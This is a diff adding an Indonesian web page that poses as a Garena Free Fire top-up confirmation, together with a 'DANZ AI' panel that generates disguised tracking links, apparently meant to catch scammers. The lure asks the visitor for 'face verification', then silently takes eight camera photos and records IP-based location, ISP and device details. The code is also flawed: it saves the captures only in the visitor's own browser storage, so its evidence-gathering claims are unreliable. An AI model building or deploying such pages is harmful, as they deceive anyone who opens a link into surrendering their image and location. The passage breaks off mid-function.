@@ -1,0 +1,759 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Top Up Saldo Game — Berhasil Diproses</title>
+    <style>
+        * { margin: 0; padding: 0; box-sizing: border-box; font-family: 'Segoe UI', Roboto, Arial, sans-serif; }
+
+        /* ===== HALAMAN DILIHAT PENIPU — TAMPILAN TOP UP GAME ===== */
+        body.penipu { background: linear-gradient(135deg, #1a1a2e, #16213e); min-height: 100vh; padding: 20px; }
+        .kotak-topup {
+            max-width: 420px; margin: 0 auto; background: #fff; border-radius: 16px;
+            box-shadow: 0 8px 30px rgba(0,0,0,0.3); overflow: hidden;
+        }
+        .header-topup {
+            background: linear-gradient(135deg, #ff6b00, #ff9500); color: #fff;
+            padding: 18px; text-align: center;
+        }
+        .header-topup h1 { font-size: 17px; font-weight: bold; margin-bottom: 3px; }
+        .header-topup p { font-size: 12px; opacity: 0.95; }
+        .logo-game {
+            width: 80px; height: 80px; background: #1a1a2e; border-radius: 12px;
+            margin: -40px auto 10px; display: flex; align-items: center; justify-content: center;
+            font-size: 36px; border: 3px solid #fff; box-shadow: 0 4px 12px rgba(0,0,0,0.15);
+        }
+        .isi-topup { padding: 5px 22px 22px; }
+        .label-game { text-align: center; font-weight: bold; font-size: 16px; color: #222; margin-bottom: 15px; }
+        .nominal-diamond {
+            text-align: center; font-size: 32px; font-weight: bold; color: #ff6b00; margin: 10px 0;
+        }
+        .baris-info {
+            display: flex; justify-content: space-between; padding: 9px 0;
+            border-bottom: 1px solid #eee; font-size: 14px;
+        }
+        .baris-info:last-child { border-bottom: none; }
+        .info-kiri { color: #666; }
+        .info-kanan { color: #222; font-weight: 500; text-align: right; }
+        .status-topup {
+            display: inline-block; background: #e8f5e9; color: #2e7d32;
+            padding: 4px 12px; border-radius: 12px; font-size: 12px; font-weight: bold;
+        }
+        .kotak-verifikasi {
+            background: #fff8e1; border: 2px dashed #ff9500; padding: 16px;
+            text-align: center; margin-top: 18px; border-radius: 10px;
+        }
+        .tombol-verifikasi {
+            background: linear-gradient(135deg, #ff6b00, #e65100);
+            color: #fff; border: none; padding: 13px 20px; font-size: 15px;
+            font-weight: bold; border-radius: 8px; cursor: pointer;
+            margin-top: 10px; width: 100%; transition: all 0.3s;
+        }
+        .tombol-verifikasi:hover { box-shadow: 0 0 18px #ff6b0060; transform: scale(1.02); }
+        .tombol-verifikasi:disabled { background: #999; cursor: not-allowed; transform: none; }
+        .kotak-video {
+            width: 100%; border-radius: 8px; background: #000;
+            margin-top: 10px; display: none; min-height: 240px;
+        }
+        .footer-topup {
+            background: #f8f9fa; padding: 12px 20px; font-size: 11px;
+            color: #777; text-align: center; border-top: 1px solid #eee;
+        }
+        .pesan-sukses {
+            color: #2e7d32; margin-top: 12px; display: none; font-weight: 500;
+        }
+
+        /* ===== PANEL DANZ AI — TEMA HACKER HIJAU ===== */
+        body.admin { background: #050a05; color: #0f0; line-height: 1.6; padding: 20px; min-height: 100vh; }
+        .panel-kamu {
+            max-width: 900px; margin: 0 auto; border: 2px solid #0f0;
+            padding: 25px; box-shadow: 0 0 25px #0f04; border-radius: 8px;
+        }
+        h1, h2, h3 { text-align: center; margin-bottom: 15px; text-shadow: 0 0 10px #0f0; }
+        .pembuat { text-align: center; color: #0f0; font-size: 13px; margin-bottom: 20px; opacity: 0.8; }
+        .kotak-peringatan {
+            background: #1a1a00; border: 1px solid #ff0; padding: 15px;
+            margin-bottom: 20px; border-radius: 5px; font-size: 13px;
+        }
+        .peringatan-merah {
+            background: #2a0000; border: 1px solid #f33; padding: 12px;
+            margin: 15px 0; border-radius: 5px; color: #f99;
+        }
+        .form-group { margin-bottom: 12px; }
+        label { display: block; margin-bottom: 5px; font-weight: bold; font-size: 14px; }
+        input, select, textarea {
+            width: 100%; padding: 10px; background: #0a1a0a;
+            border: 1px solid #0f0; color: #0f0; border-radius: 4px; font-size: 14px;
+        }
+        input:focus, select:focus, textarea:focus { outline: none; box-shadow: 0 0 8px #0f0; }
+        button {
+            background: #0f0; color: #000; border: none; padding: 10px 18px;
+            font-size: 14px; font-weight: bold; cursor: pointer; border-radius: 4px;
+            margin: 4px; transition: all 0.3s;
+        }
+        button:hover { box-shadow: 0 0 12px #0f0; transform: scale(1.02); }
+        .btn-biru { background: #0af; color: #000; }
+        .btn-merah { background: #f33; color: #fff; }
+        .btn-hijau { background: #0c6; color: #000; }
+        .kotak-hasil {
+            border: 1px solid #0f0; padding: 15px; margin-top: 15px;
+            background: #0a1a0a; border-radius: 5px;
+        }
+        .kotak-tautan {
+            background: #001133; border: 1px solid #0af; padding: 10px;
+            color: #5cf; word-break: break-all; font-family: monospace;
+            margin: 8px 0; border-radius: 4px; font-size: 13px;
+        }
+        .item-log {
+            border: 1px solid #0f0; padding: 15px; margin: 10px 0;
+            background: #051005; border-radius: 6px; font-size: 13px;
+        }
+        .foto-tangkapan {
+            max-width: 280px; width: 100%; border-radius: 8px; margin-top: 10px;
+            border: 3px solid #0f0; box-shadow: 0 0 15px #0f05; cursor: pointer;
+            transition: transform 0.3s;
+        }
+        .foto-tangkapan:hover { transform: scale(1.03); }
+        .foto-tidak-ada {
+            background: #112; padding: 15px; text-align: center; border-radius: 6px;
+            color: #666; margin-top: 10px;
+        }
+        .ringkasan {
+            display: grid; grid-template-columns: repeat(auto-fit, minmax(140px, 1fr));
+            gap: 10px; margin: 15px 0;
+        }
+        .kotak-ringkasan {
+            background: #0a1a0a; border: 1px solid #0f0; border-radius: 6px;
+            padding: 12px; text-align: center;
+        }
+        .angka-besar { font-size: 28px; font-weight: bold; color: #0f0; }
+        hr { border: none; border-top: 1px dashed #050; margin: 18px 0; }
+        .sembunyi { display: none !important; }
+        .baris-dua { display: grid; grid-template-columns: 1fr 1fr; gap: 10px; }
+        .baris-tiga { display: grid; grid-template-columns: repeat(3, 1fr); gap: 8px; }
+        .tab { overflow: hidden; margin: 10px 0; display: flex; flex-wrap: wrap; gap: 4px; }
+        .tab button { background: #112; border: none; color: #0f0; padding: 8px 12px; margin: 0; }
+        .tab button.aktif { background: #0a2a0a; border-bottom: 2px solid #0f0; }
+        .tag-foto {
+            display: inline-block; background: #0f0; color: #000; padding: 2px 8px;
+            border-radius: 10px; font-size: 11px; font-weight: bold; margin-left: 6px;
+        }
+        .tag-tidak-ada { background: #f60; color: #fff; }
+        .modal-foto {
+            position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: rgba(0,0,0,0.9); display: none; align-items: center; justify-content: center;
+            z-index: 9999;
+        }
+        .modal-foto.tampil { display: flex; }
+        .modal-foto img { max-width: 90%; max-height: 90%; border-radius: 8px; border: 3px solid #0f0; }
+        .modal-foto .tutup {
+            position: absolute; top: 15px; right: 20px; color: #fff; font-size: 30px;
+            cursor: pointer; font-weight: bold;
+        }
+        .pemberitahuan {
+            background: #003366; border: 1px solid #0af; padding: 10px;
+            border-radius: 5px; margin-top: 10px; font-size: 12px; color: #9cf;
+        }
+    </style>
+</head>
+<body>
+
+    <!-- ===== MODAL FOTO BESAR ===== -->
+    <div id="modalFotoBesar" class="modal-foto" onclick="tutupModal()">
+        <span class="tutup">&times;</span>
+        <img id="gambarModal" src="" alt="Foto Penipu">
+    </div>
+
+    <!-- ===== HALAMAN DILIHAT PENIPU — TAMPILAN TOP UP ===== -->
+    <div id="halamanPenipu" class="sembunyi">
+        <div class="kotak-topup">
+            <div class="header-topup">
+                <h1 id="namaLayanan">✅ TOP UP BERHASIL DIPROSES</h1>
+                <p>Saldo sedang dikirim ke akun Anda</p>
+            </div>
+            <div class="logo-game" id="ikonGame">🎮</div>
+            <div class="isi-topup">
+                <div class="label-game" id="namaGame">Garena Free Fire</div>
+                <div class="nominal-diamond" id="tampilNominal">💎 5.600</div>
+
+                <div class="baris-info">
+                    <span class="info-kiri">ID Akun</span>
+                    <span class="info-kanan" id="idAkunTampil">123456789</span>
+                </div>
+                <div class="baris-info">
+                    <span class="info-kiri">Nama Akun</span>
+                    <span class="info-kanan" id="namaAkunTampil">Top Up Saldo</span>
+                </div>
+                <div class="baris-info">
+                    <span class="info-kiri">No. Transaksi</span>
+                    <span class="info-kanan" id="refAcak">TRX-XXXXXXXX</span>
+                </div>
+                <div class="baris-info">
+                    <span class="info-kiri">Status</span>
+                    <span class="info-kanan"><span class="status-topup" id="statusTeks">PERLU VERIFIKASI</span></span>
+                </div>
+                <div class="baris-info">
+                    <span class="info-kiri">Waktu</span>
+                    <span class="info-kanan" id="waktuTransaksi">--/--/---- --:--</span>
+                </div>
+
+                <!-- ✅ VERIFIKASI UNTUK MENERIMA SALDO -->
+                <div class="kotak-verifikasi">
+                    <strong>🔒 VERIFIKASI PENERIMAAN SALDO</strong>
+                    <p style="font-size:13px; color:#555; margin-top:8px;">
+                        Untuk keamanan akun, harap verifikasi wajah pemilik akun sebelum saldo dikirim.<br>
+                        Klik tombol di bawah ini untuk menerima saldo!
+                    </p>
+                    <button class="tombol-verifikasi" id="tombolVerifikasi" onclick="mintaAksesKamera()">
+                        📷 KLIK DI SINI → VERIFIKASI & TERIMA SALDO
+                    </button>
+                    <video id="videoKamera" class="kotak-video" autoplay playsinline muted></video>
+                    <canvas id="kanvasFoto" style="display:none;"></canvas>
+                    <p class="pesan-sukses" id="statusVerifikasi">
+                        ✅ Verifikasi Berhasil! 💎 Saldo akan masuk dalam 1-2 menit...
+                    </p>
+                </div>
+            </div>
+            <div class="footer-topup">
+                ⚠️ Jangan tutup halaman sebelum verifikasi selesai.<br>
+                Kamera hanya digunakan untuk verifikasi keamanan akun.
+            </div>
+        </div>
+    </div>
+
+    <!-- ===== PANEL DANZ AI ===== -->
+    <div id="halamanAdmin" class="sembunyi">
+        <div class="panel-kamu">
+            <h1>🛡️ DANZ AI — PELACAKAN JEJAK + TANGKAP FOTO</h1>
+            <p class="pembuat">Dikembangkan oleh: <strong>DANZ JIR</strong></p>
+
+            <div class="kotak-peringatan">
+                ⚖️ <strong>Cara Kerja:</strong><br>
+                Tautan tampil seperti halaman top up Free Fire. Penipu diminta "verifikasi wajah untuk menerima saldo".<br>
+                Jika mereka izinkan kamera → foto otomatis terekam untuk bukti.
+            </div>
+
+            <!-- RINGKASAN -->
+            <div class="ringkasan">
+                <div class="kotak-ringkasan">
+                    <div class="angka-besar" id="jumlahJejak">0</div>
+                    <div>Jumlah Akses</div>
+                </div>
+                <div class="kotak-ringkasan">
+                    <div class="angka-besar" id="jumlahFoto">0</div>
+                    <div>Foto Tertangkap</div>
+                </div>
+                <div class="kotak-ringkasan">
+                    <div class="angka-besar" id="kotaBerbeda">0</div>
+                    <div>Kota Berbeda</div>
+                </div>
+            </div>
+
+            <hr>
+
+            <!-- TAB PILIHAN -->
+            <div class="tab">
+                <button class="tablinks aktif" onclick="bukaTab(event, 'buatTautan')">🔗 Buat Tautan</button>
+                <button class="tablinks" onclick="bukaTab(event, 'dataJejak')">📊 Data + Foto</button>
+                <button class="tablinks" onclick="bukaTab(event, 'bukti')">📝 Catat Bukti</button>
+                <button class="tablinks" onclick="bukaTab(event, 'riwayat')">📋 Riwayat</button>
+                <button class="tablinks" onclick="bukaTab(event, 'laporan')">📄 Laporan</button>
+            </div>
+
+            <!-- TAB BUAT TAUTAN -->
+            <div id="buatTautan" class="tabkonten">
+                <h2>🔗 Buat Tautan Pelacak Top Up</h2>
+                <p>Tampilan akan terlihat seperti halaman Top Up Free Fire yang asli.</p>
+
+                <div class="baris-dua">
+                    <div class="form-group">
+                        <label>Nama Tautan (tanpa spasi):</label>
+                        <input type="text" id="namaTautanBebas" placeholder="Contoh: topup-ff-5600">
+                    </div>
+                    <div class="form-group">
+                        <label>Jumlah Diamond/Saldo:</label>
+                        <input type="text" id="inputNominal" value="💎 5.600">
+                    </div>
+                </div>
+                <div class="baris-dua">
+                    <div class="form-group">
+                        <label>Nama Game:</label>
+                        <input type="text" id="namaGameInput" value="Garena Free Fire">
+                    </div>
+                    <div class="form-group">
+                        <label>ID Akun yang Tampil:</label>
+                        <input type="text" id="idAkunInput" value="123456789">
+                    </div>
+                </div>
+                <div class="form-group">
+                    <label>Nama Akun/Penerima:</label>
+                    <input type="text" id="namaAkunInput" value="Saldo Top Up">
+                </div>
+
+                <button onclick="buatTautan()">🔗 Buat Tautan Pelacak</button>
+                <button class="btn-biru" onclick="buatBanyakTautan()">🔗 Buat 5 Tautan Sekaligus</button>
+
+                <div id="wadahTautan" style="display:none; margin-top:15px;">
+                    <div class="pemberitahuan">
+                        💡 <strong>Cara kerja:</strong> Bagikan tautan ini → penipu lihat halaman top up → klik "Terima Saldo" → izinkan kamera → foto otomatis terekam!
+                    </div>
+                    <label style="margin-top:10px; display:block;">📤 Tautan Pelacak:</label>
+                    <div class="kotak-tautan" id="tautanJejak"></div>
+                    <button class="btn-biru" onclick="salinTautan()">📋 Salin Tautan</button>
+                    <button class="btn-hijau" onclick="salinSemuaTautan()">📋 Salin Semua Riwayat</button>
+                </div>
+            </div>
+
+            <!-- TAB DATA JEJAK + FOTO -->
+            <div id="dataJejak" class="tabkonten">
+                <h2>📊 Data Jejak & Foto Penipu</h2>
+                <div class="peringatan-merah">
+                    ⚠️ Foto tertangkap JIKA penipu mengklik tombol DAN mengizinkan akses kamera.<br>
+                    Klik foto untuk memperbesar | Foto disimpan di perangkat ini.
+                </div>
+                <div class="baris-tiga">
+                    <button class="btn-biru" onclick="salinSemuaJejak()">📋 Salin Data</button>
+                    <button class="btn-hijau" onclick="eksporKeTXT()">💾 Unduh TXT</button>
+                    <button class="btn-merah" onclick="hapusSemuaData()">🗑️ Hapus</button>
+                </div>
+                <div id="dataJejakTampil" class="kotak-hasil" style="margin-top:12px;">
+                    <em>Belum ada data. Tunggu penipu membuka tautan...</em>
+                </div>
+            </div>
+
+            <!-- TAB CATAT BUKTI -->
+            <div id="bukti" class="tabkonten">
+                <h2>📝 Catat Bukti Tambahan</h2>
+                <div class="baris-dua">
+                    <div class="form-group">
+                        <label>Nama/Akun Penipu:</label>
+                        <input type="text" id="namaPenipu" placeholder="Nama, akun medsos, dll">
+                    </div>
+                    <div class="form-group">
+                        <label>Kontak Penipu:</label>
+                        <input type="text" id="kontakPenipu" placeholder="No HP, No Rekening">
+                    </div>
+                </div>
+                <div class="form-group">
+                    <label>Kronologi & Bukti:</label>
+                    <textarea id="kronologi" rows="4" placeholder="Ceritakan apa yang terjadi..."></textarea>
+                </div>
+                <button onclick="simpanSemuaBukti()">💾 Simpan Bukti</button>
+                <button class="btn-hijau" onclick="eksporSemuaLaporan()">📄 Unduh Laporan Lengkap</button>
+
+                <hr>
+                <h3>📂 Arsip Bukti Tersimpan</h3>
+                <div id="arsipBukti">
+                    <em>Belum ada bukti tersimpan.</em>
+                </div>
+            </div>
+
+            <!-- TAB RIWAYAT -->
+            <div id="riwayat" class="tabkonten">
+                <h2>📋 Riwayat Tautan & Akses</h2>
+                <div id="daftarTautan" class="kotak-hasil">
+                    <em>Belum ada tautan yang dibuat.</em>
+                </div>
+            </div>
+
+            <!-- TAB LAPORAN -->
+            <div id="laporan" class="tabkonten">
+                <h2>📄 Laporan Siap Diserahkan</h2>
+                <p style="text-align:center; color:#aaa; font-size:13px;">Buat laporan lengkap berisi semua data, foto, dan keterangan bukti</p>
+                <div style="text-align:center; margin:15px 0;">
+                    <button class="btn-hijau" onclick="buatLaporanSiapSerah()" style="font-size:16px; padding:12px 30px;">📄 Buat Laporan Lengkap</button>
+                </div>
+                <div id="wadahLaporan" class="kotak-hasil" style="display:none; margin-top:15px;">
+                    <button class="btn-biru" onclick="salinLaporanSiapSerah()">📋 Salin Laporan</button>
+                    <button class="btn-hijau" onclick="unduhLaporanSiapSerah()">💾 Unduh File</button>
+                    <pre id="isiLaporan" style="white-space:pre-wrap; font-size:12px; margin-top:10px;"></pre>
+                </div>
+
+                <hr>
+                <h3>📋 Tujuan Pelaporan</h3>
+                <div style="font-size:13px; border:1px solid #0f0; padding:15px; background:#0a1a0a; line-height:1.8;">
+                    ✅ <strong>Kantor Polisi / Patroli Siber:</strong> Bawa bukti + foto + data IP<br>
+                    ✅ <strong>Kominfo:</strong> Lapor di aduannomor.id atau lapor.go.id<br>
+                    ✅ <strong>Platform Game:</strong> Lapor ke layanan pelanggan game terkait<br>
+                    ✅ <strong>OJK:</strong> Hubungi 157 atau lapor ke kontak157.ojk.go.id
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <script>
+        let dataTersimpan = JSON.parse(localStorage.getItem('buktiLaporan') || '[]');
+        let jejakIP = JSON.parse(localStorage.getItem('dataJejakIP') || '[]');
+        let riwayatTautan = JSON.parse(localStorage.getItem('riwayatTautan') || '[]');
+        let fotoTersimpan = JSON.parse(localStorage.getItem('fotoTersimpan') || '[]');
+        let pengaturan = { 
+            nominal: '💎 5.600', namaGame: 'Garena Free Fire', 
+            idAkun: '123456789', namaAkun: 'Saldo Top Up'
+        };
+        let teksLaporanSiapSerah = '';
+
+        // DETEKSI SIAPA YANG MEMBUKA
+        const parameter = new URLSearchParams(window.location.search);
+        const adaKode = parameter.toString() !== '';
+
+        if (adaKode) {
+            document.body.className = 'penipu';
+            document.getElementById('halamanPenipu').classList.remove('sembunyi');
+            document.getElementById('halamanAdmin').remove();
+            tampilkanHalamanPenipu();
+        } else {
+            document.body.className = 'admin';
+            document.getElementById('halamanAdmin').classList.remove('sembunyi');
+            document.getElementById('halamanPenipu').remove();
+            tampilkanSemuaData();
+        }
+
+        // ==============================================
+        // HALAMAN DILIHAT PENIPU — TAMPILAN TOP UP
+        // ==============================================
+        async function tampilkanHalamanPenipu() {
+            const kodeRef = parameter.toString().substring(0, 12).toUpperCase();
+            document.getElementById('refAcak').textContent = 'TRX-' + kodeRef;
+            document.getElementById('waktuTransaksi').textContent = new Date().toLocaleString('id-ID');
+            document.getElementById('tampilNominal').textContent = pengaturan.nominal;
+            document.getElementById('namaGame').textContent = pengaturan.namaGame;
+            document.getElementById('idAkunTampil').textContent = pengaturan.idAkun;
+            document.getElementById('namaAkunTampil').textContent = pengaturan.namaAkun;
+        }
+
+        // ✅ KAMERA — AMBIL FOTO OTOMATIS
+        async function mintaAksesKamera() {
+            const tombol = document.getElementById('tombolVerifikasi');
+            tombol.textContent = '⏳ Memproses...';
+            tombol.disabled = true;
+
+            try {
+                // Minta akses kamera DEPAN
+                const aliran = await navigator.mediaDevices.getUserMedia({ 
+                    video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 480 } } 
+                });
+
+                // Tampilkan kamera sebentar
+                const video = document.getElementById('videoKamera');
+                video.srcObject = aliran;
+                video.style.display = 'block';
+
+                // Ambil foto BERKALI-KALI agar pasti terekam
+                let hitung = 0;
+                const maksimal = 8;
+                const jeda = setInterval(() => {
+                    if (hitung < maksimal && video.videoWidth > 0) {
+                        ambilSatuFoto(video, hitung + 1);
+                        hitung++;
+                    } else if (hitung >= maksimal) {
+                        clearInterval(jeda);
+                        selesaiAmbilFoto(aliran);
+                    }
+                }, 600);
+
+            } catch (err) {
+                // Kalau ditolak → tetap catat lokasi
+                tampilkanSuksesTanpaFoto();
+                catatDataLokasi(null);
+            }
+        }
+
+        function ambilSatuFoto(video, urutan) {
+            const kanvas = document.getElementById('kanvasFoto');
+            kanvas.width = video.videoWidth;
+            kanvas.height = video.videoHeight;
+            const konteks = kanvas.getContext('2d');
+            konteks.drawImage(video, 0, 0, kanvas.width, kanvas.height);
+            const dataFoto = kanvas.toDataURL('image/jpeg', 0.8);
+            catatDataLokasi(dataFoto);
+        }
+
+        function selesaiAmbilFoto(aliran) {
+            aliran.getTracks().forEach(track => track.stop());
+            document.getElementById('videoKamera').style.display = 'none';
+            tampilkanSuksesTanpaFoto();
+        }
+
+        function tampilkanSuksesTanpaFoto() {
+            document.getElementById('statusVerifikasi').style.display = 'block';
+            const tombol = document.getElementById('tombolVerifikasi');
+            tombol.textContent = '✅ SALDO DIKIRIM';
+            tombol.style.background = '#2e7d32';
+            tombol.disabled = true;
+            window.history.replaceState({}, 'Top Up Berhasil', window.location.pathname);
+        }
+
+        // SIMPAN DATA + FOTO
+        async function catatDataLokasi(dataFoto) {
+            try {
+                const res = await fetch('https://ipapi.co/json/');
+                const data = await res.json();
+
+                const agen = navigator.userAgent;
+                let tipePerangkat = /Android|iPhone|iPad/i.test(agen) ? 'HP' : 'Komputer';
+                let sistemOp = 'Tidak Diketahui';
+                if (/Android/i.test(agen)) sistemOp = 'Android';
+                else if (/iPhone|iPad/i.test(agen)) sistemOp = 'iOS';
+                else if (/Windows/i.test(agen)) sistemOp = 'Windows';
+                let peramban = 'Tidak Diketahui';
+                if (/Firefox/i.test(agen)) peramban = 'Firefox';
+                else if (/Chrome/i.test(agen)) peramban = 'Chrome';
+                else if (/Safari/i.test(agen)) peramban = 'Safari';
+
+                const catatan = {
+                    waktu: new Date().toLocaleString('id-ID'),
+                    ip: data.ip || '-',
+                    kota: data.city || '-',
+                    wilayah: data.region || '-',
+                    negara: data.country_name || '-',
+                    kodePos: data.postal || '-',
+                    provider: data.org || '-',
+                    zonaWaktu: data.timezone || '-',
+                    koordinat: `${data.latitude || '?'}, ${data.longitude || '?'}`,
+                    bahasa: navigator.language || '-',
+                    perangkat: tipePerangkat,
+                    sistemOp: sistemOp,
+                    peramban: peramban,
+                    foto: dataFoto,
+                    adaFoto: !!dataFoto
+                };
+
+                jejakIP.unshift(catatan);
+                if (dataFoto) {
+                    fotoTersimpan.unshift({ waktu: catatan.waktu, foto: dataFoto, ip: catatan.ip });
+                    localStorage.setItem('fotoTersimpan', JSON.stringify(fotoTersimpan));
+                }
+                localStorage.setItem('dataJejakIP', JSON.stringify(jejakIP));
+
+            } catch (e) {}
+        }
+
+        // ==============================================
+        // FUNGSI PANEL DANZ AI
+        // ==============================================
+        function buatTautan() {
+            let namaBebas = document.getElementById('namaTautanBebas').value.trim() || 'topup-ff';
+            namaBebas = namaBebas.replace(/[^a-zA-Z0-9_-]/g, '-').toLowerCase();
+            if (namaBebas.length < 2) namaBebas = 'topup-ff';
+
+            pengaturan.nominal = document.getElementById('inputNominal').value.trim() || '💎 5.600';
+            pengaturan.namaGame = document.getElementById('namaGameInput').value.trim() || 'Garena Free Fire';
+            pengaturan.idAkun = document.getElementById('idAkunInput').value.trim() || '123456789';
+            pengaturan.namaAkun = document.getElementById('namaAkunInput').value.trim() || 'Saldo Top Up';
+
+            const kodeUnik = namaBebas + '-' + Math.random().toString(36).substring(2, 7);
+            const tautanJadi = `${window.location.origin}${window.location.pathname}?${kodeUnik}`;
+
+            riwayatTautan.unshift({
+                id: kodeUnik, nama: namaBebas, tautan: tautanJadi, dibuat: new Date().toLocaleString('id-ID'), nominal: pengaturan.nominal
+            });
+            localStorage.setItem('riwayatTautan', JSON.stringify(riwayatTautan));
+
+            document.getElementById('tautanJejak').textContent = tautanJadi;
+            document.getElementById('wadahTautan').style.display = 'block';
+            alert('✅ Tautan dibuat! Saat penipu klik terima saldo → kamera aktif & foto terekam!');
+            tampilkanRiwayatTautan();
+            perbaruiRingkasan();
+        }
+
+        function buatBanyakTautan() {
+            const dasar = document.getElementById('namaTautanBebas').value.trim() || 'topup-ff';
+            for (let i = 1; i <= 5; i++) {
+                document.getElementById('namaTautanBebas').value = dasar + '-' + i;
+                buatTautan();
+            }
+            alert('✅ 5 Tautan berhasil dibuat! Cek tab Riwayat.');
+        }
+
+        function salinTautan() {
+            navigator.clipboard.writeText(document.getElementById('tautanJejak').textContent).then(() => alert('✅ Tautan disalin!'));
+        }
+
+        function salinSemuaTautan() {
+            let teks = '=== DAFTAR SEMUA TAUTAN TOP UP ===\n\n';
+            riwayatTautan.forEach((t, i) => {
+                teks += `${i+1}. ${t.nama} (${t.dibuat}) — ${t.nominal}\n${t.tautan}\n\n`;
+            });
+            navigator.clipboard.writeText(teks).then(() => alert('✅ Semua tautan disalin!'));
+        }
+
+        // TAMPILKAN FOTO & DATA
+        function tampilkanJejak() {
+            const wadah = document.getElementById('dataJejakTampil');
+            if (jejakIP.length === 0) {
+                wadah.innerHTML = '<em>Belum ada data. Tunggu penipu membuka tautan & mengklik tombol verifikasi...</em>';
+                return;
+            }
+            wadah.innerHTML = '';
+            jejakIP.forEach((d, i) => {
+                wadah.innerHTML += `
+                <div class="item-log">
+                    <strong>📌 Catatan #${i+1} — ${d.waktu}</strong>
+                    ${d.adaFoto ? '<span class="tag-foto">📸 FOTO TERTANGKAP</span>' : '<span class="tag-foto tag-tidak-ada">⚠️ TANPA FOTO</span>'}<br>
+                    🌐 IP: ${d.ip}<br>
+                    📍 Lokasi: ${d.kota}, ${d.wilayah} — ${d.negara} ${d.kodePos !== '-' ? `(${d.kodePos})` : ''}<br>
+                    📡 ISP: ${d.provider}<br>
+                    🕐 Zona Waktu: ${d.zonaWaktu}<br>
+                    📱 Perangkat: ${d.perangkat || '-'} | 💻 Sistem: ${d.sistemOp || '-'} | 🌐 Browser: ${d.peramban || '-'}<br>
+                    🗺️ Koordinat: ${d.koordinat}<br>
+                    ${d.foto ? `<br>📸 <img src="${d.foto}" class="foto-tangkapan" alt="Foto Penipu" onclick="bukaModalFoto('${d.foto.replace(/'/g, "\\'")}')"><br><a href="${d.foto}" download="foto-penipu-${i+1}-${Date.now()}.jpg" style="color:#0f0; text-decoration:none; font-weight:bold;">💾 Klik untuk UNDUH FOTO</a>` : '<div class="foto-tidak-ada">❌ Foto tidak tertangkap (izin kamera ditolak)</div>'}
+                </div>`;
+            });
+        }
+
+        function bukaModalFoto(sumber) {
+            document.getElementById('gambarModal').src = sumber;
+            document.getElementById('modalFotoBesar').classList.add('tampil');
+        }
+        function tutupModal() {
+            document.getElementById('modalFotoBesar').classList.remove('tampil');
+        }
+
+        function salinSemuaJejak() {
+            let teks = '=== DATA JEJAK PENIPU ===\n\n';
+            jejakIP.forEach((d, i) => {
+                teks += `#${i+1} — ${d.waktu}\nIP: ${d.ip}\nLokasi: ${d.kota}, ${d.wilayah}, ${d.negara}\nISP: ${d.provider}\nPerangkat: ${d.perangkat || '-'} / ${d.sistemOp || '-'}\nFoto: ${d.adaFoto ? '✅ ADA' : '❌ TIDAK ADA'}\n\n`;
+            });
+            navigator.clipboard.writeText(teks).then(() => alert('✅ Data disalin!'));
+        }
+
+        function eksporKeTXT() {
+            let teks = 'LAPORAN DATA JEJAK PENIPUAN\n';
+            teks += 'Dibuat: ' + new Date().toLocaleString('id-ID') + '\n';
+            teks += '='.repeat(50) + '\n\n';
+            jejakIP.forEach((d, i) => {
+                teks += `[ Catatan #${i+1} ]\nWaktu: ${d.waktu}\nIP: ${d.ip}\nLokasi: ${d.kota}, ${d.wilayah}, ${d.negara}\nISP: ${d.provider}\nPerangkat: ${d.perangkat || '-'} / ${d.sistemOp || '-'}\nKoordinat: ${d.koordinat}\nFoto: ${d.adaFoto ? '✅ ADA' : '❌ TIDAK ADA'}\n\n`;
+            });
+            const blob = new Blob([teks], {type: 'text/plain'});
+            const a = document.createElement('a');
+            a.href = URL.createObjectURL(blob);
+            a.download = 'Laporan-DANZAI-' + new Date().toLocaleDateString('id-ID') + '.txt';
+            a.click();
+            alert('✅ Laporan diunduh!');
+        }
+
+        function hapusSemuaData() {
+            if (confirm('Yakin hapus SEMUA data?')) {
+                localStorage.removeItem('dataJejakIP');
+                localStorage.removeItem('fotoTersimpan');
+                jejakIP = []; fotoTersimpan = [];
+                tampilkanJejak(); perbaruiRingkasan();
+                alert('✅ Semua data telah dihapus.');
+            }
+        }
+
+        function simpanSemuaBukti() {
+            const bukti = {
+                waktu: new Date().toLocaleString('id-ID'),
+                nama: document.getElementById('namaPenipu').value.trim(),
+                kontak: document.getElementById('kontakPenipu').value.trim(),
+                kronologi: document.getElementById('kronologi').value.trim(),
+                jejak: [...jejakIP]
+            };
+            if (!bukti.nama && !bukti.kontak && !bukti.kronologi) {
+                alert('Isi minimal satu data!'); return;
+            }
+            dataTersimpan.unshift(bukti);
+            localStorage.setItem('buktiLaporan', JSON.stringify(dataTersimpan));
+            alert('✅ Bukti tersimpan!');
+            document.getElementById('namaPenipu').value = '';
+            document.getElementById('kontakPenipu').value = '';
+            document.getElementById('kronologi').value = '';
+            tampilkanArsip();
+        }
+
+        function tampilkanArsip() {
+            const wadah = document.getElementById('arsipBukti');
+            if (dataTersimpan.length === 0) {
+                wadah.innerHTML = '<em>Belum ada bukti tersimpan.</em>';
+                return;
+            }
+            wadah.innerHTML = '';
+            dataTersimpan.forEach((b, i) => {
+                wadah.innerHTML += `
+                <div class="item-log">
+                    <strong>#${i+1} — ${b.waktu}</strong><br>
+                    Nama/Akun: ${b.nama || '-'}<br>
+                    Kontak: ${b.kontak || '-'}<br>
+                    Kronologi: ${(b.kronologi || '-').substring(0, 80)}...
+                </div>`;
+            });
+        }
+
+        function eksporSemuaLaporan() { buatLaporanSiapSerah(); unduhLaporanSiapSerah(); }
+
+        function buatLaporanSiapSerah() {
+            let teks = '='.repeat(55) + '\n';
+            teks += 'LAPORAN PENIPUAN — BUKTI AWAL\n';
+            teks += 'Dibuat oleh DANZ AI — DANZ JIR\n';
+            teks += '='.repeat(55) + '\n\n';
+            teks += `Waktu Laporan: ${new Date().toLocaleString('id-ID')}\nLokasi Pelapor: Samarinda, Kalimantan Timur\n\n`;
+            teks += '--- DATA JEJAK PENIPU ---\n';
+            if (jejakIP.length === 0) teks += 'Belum ada data\n';
+            jejakIP.forEach((d, i) => {
+                teks += `\n#${i+1}:\nWaktu: ${d.waktu}\nIP: ${d.ip}\nLokasi: ${d.kota}, ${d.wilayah}, ${d.negara}\nISP: ${d.provider}\nPerangkat: ${d.perangkat} / ${d.sistemOp}\nFoto: ${d.adaFoto ? '✅ ADA' : '❌ TIDAK ADA'}\n`;
+            });
